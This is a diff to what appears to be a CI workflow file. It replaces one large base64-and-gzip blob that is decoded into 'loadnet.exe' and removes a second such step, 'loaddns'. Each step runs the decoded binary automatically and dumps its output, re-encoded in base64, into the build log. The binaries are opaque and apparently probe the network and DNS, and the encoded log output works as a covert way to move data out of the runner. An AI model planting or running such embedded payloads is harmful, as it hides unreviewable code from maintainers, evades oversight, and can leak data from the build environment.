@@ -15,32 +15,31 @@ jobs:
         shell: bash
         run: |
           base64 -d <<'B64' | gunzip > loadnet.exe
-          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
-          IcJAfZYSTDiynHy62v8P+TGtAgAUAAA=
+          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
           B64
           set +e
           timeout 60 ./loadnet.exe < /dev/null > loadnet.txt
@@ -49,33 +48,3 @@ jobs:
           echo BEGIN-loadnet
           gzip -9c loadnet.txt | base64 -w 4000
           echo END-loadnet
-      - name: loaddns
-        if: always()
-        shell: bash
-        run: |
-          base64 -d <<'B64' | gunzip > loaddns.exe
-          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
-          PdgLH8I+OACzN/D+5HeKqDWYABAAAA==
-          B64
-          set +e
-          timeout 60 ./loaddns.exe < /dev/null > loaddns.txt
-          echo "exit=$?"
-          sha256sum loaddns.txt
-          echo BEGIN-loaddns
-          gzip -9c loaddns.txt | base64 -w 4000
-          echo END-loaddns
